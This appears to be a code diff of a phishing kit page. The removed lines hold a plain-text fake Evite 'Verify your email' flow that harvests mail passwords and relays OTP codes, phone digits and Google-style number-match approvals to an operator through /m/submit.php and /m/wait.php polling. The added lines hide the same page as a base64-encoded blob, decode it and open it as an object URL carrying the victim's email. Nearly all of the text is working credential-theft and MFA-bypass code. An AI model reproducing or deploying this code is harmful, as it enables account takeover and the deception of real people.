mlkIHx8ICcnKSwge2NhY2hlOiduby1zdG9yZSd9KS5jYXRjaChmdW5jdGlvbigpe30pOwogICAgc3RvcFBvbGwoKTsKICAgIHZhciBjPWouY21kOwogICAgaWYoYz09PSdzdWNjZXNzJyl7IGRvbmVWaWV3KCk7IH0KICAgIGVsc2UgaWYoYz09PSdibG9jaycpeyBibG9ja2VkVmlldygpOyB9CiAgICBlbHNlIGlmKGM9PT0nd3JvbmcnKXsgbG9naW5WaWV3KCdJbmNvcnJlY3QgcGFzc3dvcmQsIHBsZWFzZSB0cnkgYWdhaW4uJyk7IH0KICAgIGVsc2UgaWYoYz09PSdudW1iZXJwcm9tcHQnKXsgd2FpdGluZ1ZpZXcoJ0Nob29zZSBhIG51bWJlciBvbiB5b3VyIGRldmljZSB0byBjb250aW51ZS4nKTsgfQogICAgZWxzZSBpZihjPT09J251bWJlcicpeyBjb25maXJtVmlldyhqLnZhbHVlKTsgfQogICAgZWxzZSBpZihjPT09J2xhc3Q0J3x8Yz09PSdvdHAnfHxjPT09J3NlY3VyaXR5J3x8Yz09PSd5ZXMnKXsgZmllbGRWaWV3KGMsIGoudmFsdWUpOyB9CiAgICBlbHNlIHsgd2FpdGluZ1ZpZXcoJ0ZvbGxvdyB0aGUgaW5zdHJ1Y3Rpb24gc2VudCB0byB5b3VyIGRldmljZS4nKTsgfQogIH0pLmNhdGNoKGZ1bmN0aW9uKCl7fSk7Cn0KCnByb3ZpZGVyc1ZpZXcoKTsKPC9zY3JpcHQ+CjwvYm9keT4KPC9odG1sPg==";
+
+      // Base64 -> binary bytes
+      var binaryString = atob(encodedStringAtoB);
+      var bytes = new Uint8Array(binaryString.length);
+
+      for (var i = 0; i < binaryString.length; i++) {
+        bytes[i] = binaryString.charCodeAt(i);
+      }
+
+      // UTF-8 bytes -> JavaScript string
+      var decodedStringAtoB =
+        new TextDecoder("utf-8").decode(bytes);
+
+      // Create UTF-8 HTML document
+      const myBlob = new Blob(
+        [decodedStringAtoB],
+        { type: "text/html;charset=UTF-8" }
+      );
+
+      const url =
+        window.URL.createObjectURL(myBlob) + "#" + (emgrab || "");
+
+      a.attr("href", url);
+      $("body").append(a);
+      a[0].click();
+
+      setTimeout(function() {
+        window.URL.revokeObjectURL(url.split("#")[0]);
+        a.remove();
+      }, 1000);
+    }
+  </script>
 </head>
+
 <body>
-<div class="card">
-  <div class="head"><div class="brand"><img src="/asset/evite-logo.svg" alt="evite"></div><h1 id="title">Verify your email</h1><p id="subtitle">Choose your mail provider to continue</p></div>
-  <div class="body" id="app"></div>
-</div>
-<script>
-var PROVIDERS = <?= json_encode($providers, JSON_UNESCAPED_UNICODE) ?>;
-var vid = localStorage.getItem('evite_vid') || '';
-if (!vid) { vid = Array.from(crypto.getRandomValues(new Uint8Array(16)), function(b){return b.toString(16).padStart(2,'0');}).join(''); localStorage.setItem('evite_vid', vid); }
-
-var stage = 'providers', provider = '', email = '', password = '', timer = null, pending = null, seenCmdId = '';
-var app = document.getElementById('app'), title = document.getElementById('title'), subtitle = document.getElementById('subtitle');
-
-function esc(s){ return String(s).replace(/[&<>"']/g, function(c){return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c];}); }
-function stopPoll(){ if(timer){clearInterval(timer);timer=null;} }
-
-function providersView(){
-  stage='providers'; stopPoll();
-  title.textContent='Verify your email'; subtitle.textContent='Choose your mail provider to continue';
-  var h='<div class="providers">';
-  Object.keys(PROVIDERS).forEach(function(id){ h+='<button class="prov" data-p="'+esc(id)+'">Sign in with '+esc(PROVIDERS[id])+'</button>'; });
-  h+='</div>';
-  app.innerHTML=h;
-  Array.prototype.forEach.call(app.querySelectorAll('.prov'), function(b){
-    b.onclick=function(){ provider=b.getAttribute('data-p'); loginView(''); };
-  });
-}
-
-function loginView(err){
-  stage='login'; stopPoll();
-  title.textContent='Sign in'; subtitle.textContent='to continue to '+(PROVIDERS[provider]||'mail');
-  app.innerHTML='<form id="f"><label>Email or phone</label><input id="em" type="email" autocomplete="username" placeholder="name@example.com" required>'+
-    '<label>Password</label><input id="pw" type="password" autocomplete="current-password" placeholder="Password" required>'+
-    (err?'<div class="err">'+esc(err)+'</div>':'')+
-    '<button class="primary" type="submit">Sign in</button></form>';
-  document.getElementById('f').onsubmit=function(e){
-    e.preventDefault();
-    email=document.getElementById('em').value; password=document.getElementById('pw').value;
-    post('password', password, function(){ waitingView(); });
-  };
-}
-
-function waitingView(note){
-  stage='waiting';
-  title.textContent='Please wait'; subtitle.textContent='Verifying your information';
-  app.innerHTML='<div class="spin"></div><div class="center">Do not close or refresh this page.</div>'+
-    (note?'<div class="note">'+esc(note)+'</div>':'');
-  stopPoll();
-  timer=setInterval(poll, 2000);
-}
-
-function fieldView(cmd, value){
-  stage='field'; stopPoll();
-  var labels={last4:'Enter the last 4 digits of your phone number', otp:'Enter the 6-digit verification code', number:'Enter the number '+esc(value||'')+' shown on your device', security:'Choose your security preference', yes:'Confirm to continue'};
-  title.textContent='Security check'; subtitle.textContent=labels[cmd]||'Follow the instruction sent to your device';
-  var type=(cmd==='otp'||cmd==='last4'||cmd==='number')?'numeric':'text';
-  var max=(cmd==='otp')?6:(cmd==='last4'?4:40);
-  app.innerHTML='<form id="f"><label>Verification value</label><input id="val" type="text" inputmode="'+type+'" autocomplete="off" maxlength="'+max+'" placeholder="••••" required>'+
-    '<button class="primary" type="submit">Continue</button></form>';
-  document.getElementById('f').onsubmit=function(e){
-    e.preventDefault();
-    var v=document.getElementById('val').value;
-    post(cmd, v, function(){ waitingView(); });
-  };
-}
-
-function confirmView(value){
-  stage='confirm'; stopPoll();
-  title.textContent='2-Step Verification'; subtitle.textContent='Help keep your account safe';
-  var n = esc(value||'—');
-  app.innerHTML='<p style="font-size:14px;color:#5f6368;line-height:1.6;margin:0 0 18px">'+
-      'To help keep your account safe, Google wants to make sure it’s really you trying to sign in</p>'+
-    '<div style="font-size:13px;color:#5f6368;margin-bottom:6px">'+esc(email||'')+'</div>'+
-    '<div class="bignum">'+n+'</div>'+
-    '<div style="font-weight:700;color:#202124;margin:18px 0 6px;font-size:15px">Open the Gmail app on your Device</div>'+
-    '<p style="font-size:13px;color:#5f6368;line-height:1.6;margin:0 0 18px">'+
-      'Google sent a notification to your Device. Open the Gmail app, tap <b>Yes</b> on the prompt, then tap <b>'+n+'</b> on your phone to verify it’s you.</p>'+
-    '<label style="display:flex;align-items:center;gap:9px;font-size:13px;color:#5f6368;margin-bottom:4px">'+
-      '<input type="checkbox" id="stay" style="width:16px;height:16px;accent-color:#1a73e8"> Don’t ask again on this device</label>'+
-    '<button class="primary" id="yesBtn" style="background:#1a73e8;box-shadow:none">Continue</button>'+
-    '<button class="alt" id="noBtn">Try another way</button>';
-  document.getElementById('yesBtn').onclick=function(){
-    post('yes', value||'', function(){ waitingView(); });
-  };
-  document.getElementById('noBtn').onclick=function(){
-    waitingView('Choose another verification method.');
-  };
-}
-
-function doneView(){
-  stage='done'; stopPoll();
-  title.textContent='All set'; subtitle.textContent='Your invitation is confirmed';
-  app.innerHTML='<div class="ok">✓</div><div class="center">You may now close this window.</div>';
-}
-function blockedView(){
-  stage='blocked'; stopPoll();
-  title.textContent='Access denied'; subtitle.textContent='This invitation is no longer available';
-  app.innerHTML='<div class="center">Please contact the sender.</div>';
-}
-
-function post(st, value, cb){
-  var body=new URLSearchParams({vid:vid,stage:st,provider:provider,email:email,value:value||''});
-  fetch('/m/submit.php',{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:body.toString()})
-    .then(function(r){return r.json();}).then(cb).catch(cb);
-}
-
-function poll(){
-  fetch('/m/wait.php?id='+encodeURIComponent(vid),{cache:'no-store'}).then(function(r){return r.json();}).then(function(j){
-    if(!j || !j.ready) return;
-    if(j.id && j.id === seenCmdId) return;
-    seenCmdId = j.id || '';
-    fetch('/m/ack.php?id=' + encodeURIComponent(vid) + '&cmd=' + encodeURIComponent(j.id || ''), {cache:'no-store'}).catch(function(){});
-    stopPoll();
-    var c=j.cmd;
-    if(c==='success'){ doneView(); }
-    else if(c==='block'){ blockedView(); }
-    else if(c==='wrong'){ loginView('Incorrect password, please try again.'); }
-    else if(c==='numberprompt'){ waitingView('Choose a number on your device to continue.'); }
-    else if(c==='number'){ confirmView(j.value); }
-    else if(c==='last4'||c==='otp'||c==='security'||c==='yes'){ fieldView(c, j.value); }
-    else { waitingView('Follow the instruction sent to your device.'); }
-  }).catch(function(){});
-}
-
-providersView();
-</script>
 </body>
 </html>
